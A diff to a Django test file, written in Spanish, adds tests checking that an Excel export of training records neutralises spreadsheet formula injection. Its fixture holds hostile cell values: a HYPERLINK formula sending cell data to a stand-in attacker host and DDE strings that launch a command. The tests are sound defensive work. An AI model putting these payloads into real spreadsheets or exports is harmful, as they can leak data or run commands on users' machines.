@@ -16,7 +16,7 @@ from django.core.management import CommandError, call_command
 from django.test import TestCase
 from django.urls import reverse
 
-from apps.catalogos.models import AreaFormacion, Proveedor, Proyecto, TipoModalidad
+from apps.catalogos.models import AreaFormacion, Facultad, Proveedor, Proyecto, TipoModalidad
 from apps.costos.models import GastoCapacitacion
 from apps.personas.models import MatriculaMatrizDocente, Persona
 
@@ -305,3 +305,99 @@ class ComandoMatrizExcelTests(TestCase):
         self.assertIn('Importación finalizada', salida.getvalue())
         self.assertTrue(Persona.objects.exists())
         self.assertTrue(MatriculaMatrizDocente.objects.exists())
+
+
+class SaneamientoSalidaExcelPifTests(ExcelPifBase):
+    HOSTILES = {
+        'nombre': '=HYPERLINK("http://atacante.example/?d="&A1,"Ver detalle")',
+        'proveedor': '+cmd|" /C calc"!A0',
+        'lugar': '-2+3+cmd|" /C calc"!A0',
+        'observaciones': '@SUM(1+1)*cmd|" /C calc"!A0',
+        'persona': '=1+1',
+        'cargo': '\tDocente',
+        'facultad': '\r=2+2',
+    }
+
+    def crear_capacitacion_hostil(self):
+        h = self.HOSTILES
+        proveedor = Proveedor.objects.create(nombre=h['proveedor'])
+        cap = self.crear_capacitacion(h['nombre'], proveedor=proveedor, lugar_o_enlace=h['lugar'],
+                                      observaciones=h['observaciones'])
+        cap.facultades.add(Facultad.objects.create(codigo='HOST', nombre=h['facultad']))
+        persona = Persona.objects.create(nombres=h['persona'], apellidos='Pérez',
+                                         codigo_empleado='EMP-HOST', cargo_actual=h['cargo'])
+        Participacion.objects.create(capacitacion=cap, persona=persona)
+        GastoCapacitacion.objects.create(capacitacion=cap, rubro='Transporte / Pasajes',
+                                         monto_planificado=Decimal('12.75'),
+                                         monto_ejecutado=Decimal('12.75'), estado='Ejecutado')
+        return cap
+
+    def libro_exportado(self, usuario=None):
+        return openpyxl.load_workbook(io.BytesIO(self.exportar(usuario).content))
+
+    def test_sanitizar_celda_solo_cambia_textos_con_prefijo_de_formula(self):
+        for texto in ('=A1', '+1', '-1', '@x', '\tx', '\rx'):
+            self.assertEqual(excel_pif.sanitizar_celda(texto), "'" + texto)
+        for valor in ('Taller', '', " 'ya citado", 'a=b', '2026-03-15', None, 0, -5, 12.5,
+                      Decimal('-3.10'), date(2026, 3, 15)):
+            self.assertEqual(excel_pif.sanitizar_celda(valor), valor)
+            self.assertIs(type(excel_pif.sanitizar_celda(valor)), type(valor))
+
+    def test_hyperlink_y_demas_formulas_se_exportan_como_texto(self):
+        self.crear_capacitacion_hostil()
+
+        libro = self.libro_exportado()
+
+        for hoja in libro.worksheets:
+            for fila in hoja.iter_rows():
+                for celda in fila:
+                    self.assertNotEqual(celda.data_type, 'f', f'{hoja.title}!{celda.coordinate}')
+        fila = [celda for celda in libro['Registro'][2]]
+        self.assertEqual(fila[5].value, "'" + self.HOSTILES['nombre'])
+        self.assertEqual(fila[5].data_type, 's')
+        self.assertEqual(fila[1].value, "'" + self.HOSTILES['proveedor'])
+        self.assertEqual(fila[6].value, "'" + self.HOSTILES['lugar'])
+        self.assertEqual(fila[10].value, "'" + self.HOSTILES['persona'] + ' Pérez')
+        self.assertEqual(fila[11].value, "'" + self.HOSTILES['cargo'])
+        # Al releer, el analizador XML normaliza \r a \n; lo que importa es el apóstrofo inicial.
+        self.assertEqual(fila[12].value, "'" + self.HOSTILES['facultad'].replace('\r', '\n'))
+        self.assertEqual(fila[22].value, "'" + self.HOSTILES['observaciones'])
+        participante = [celda.value for celda in libro['Participantes Normalizados'][2]]
+        self.assertEqual(participante[2], "'" + self.HOSTILES['nombre'])
+        self.assertEqual(participante[4], "'" + self.HOSTILES['persona'] + ' Pérez')
+
+    def test_numeros_y_fechas_quedan_intactos(self):
+        self.crear_capacitacion_hostil()
+
+        libro = self.libro_exportado()
+
+        fila = libro['Registro'][2]
+        self.assertEqual(fila[7].value, '2026-03-15')          # fecha: mismo texto ISO
+        self.assertEqual((fila[9].value, fila[9].data_type), (12, 'n'))      # horas
+        self.assertEqual((fila[19].value, fila[19].data_type), (12.75, 'n'))  # transporte
+        self.assertEqual((fila[21].value, fila[21].data_type), (12.75, 'n'))  # total
+        self.assertEqual(fila[19].number_format, excel_pif.USD_EXCEL_FORMAT)
+        self.assertEqual(fila[13].value, 'IGA004')
+        participante = libro['Participantes Normalizados'][2]
+        self.assertEqual(participante[3].value, '2026-03-15')
+        self.assertEqual((participante[6].value, participante[6].data_type), (12, 'n'))
+
+    def test_sin_permiso_de_montos_las_columnas_siguen_vacias_y_saneadas(self):
+        self.crear_capacitacion_hostil()
+
+        fila = [celda.value for celda in self.libro_exportado(self.lector)['Registro'][2]]
+
+        self.assertEqual(len(fila), 24)
+        self.assertEqual(fila[15:22], [None] * 7)
+        self.assertEqual(fila[5], "'" + self.HOSTILES['nombre'])
+        self.assertEqual(fila[22], "'" + self.HOSTILES['observaciones'])
+
+    def test_ida_y_vuelta_con_textos_hostiles_importa_sin_errores(self):
+        self.crear_capacitacion_hostil()
+
+        response = self.importar(self.exportar().content)
+
+        self.assertEqual(response.status_code, 200, response.content)
+        self.assertEqual(response.json()['imported_count'], 1)
+        # El apóstrofo de la exportación se conserva como texto: nunca se evalúa.
+        self.assertTrue(Capacitacion.objects.filter(nombre="'" + self.HOSTILES['nombre']).exists())
